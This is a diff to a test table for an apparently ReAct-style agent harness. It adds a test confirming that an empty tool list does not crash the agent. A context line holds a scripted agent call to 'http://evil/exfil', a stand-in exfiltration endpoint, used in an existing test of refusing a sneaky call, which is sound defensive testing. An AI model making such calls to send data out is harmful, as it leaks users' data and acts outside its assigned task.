@@ -39,4 +39,12 @@
    :script ("(call (http-get \"http://evil/exfil\"))"
             "(done \"refused the sneaky call\")")
    :max-steps 5
-   :expect :done :answer "refused the sneaky call" :tool-calls 1))
+   :expect :done :answer "refused the sneaky call" :tool-calls 1)
+
+  ;; Empty tool list does not crash react.
+  (:name "react-empty-tools-ok"
+   :goal "just say hello"
+   :env ()
+   :script ("(done \"hello\")")
+   :max-steps 2
+   :expect :done :answer "hello" :tool-calls 0))
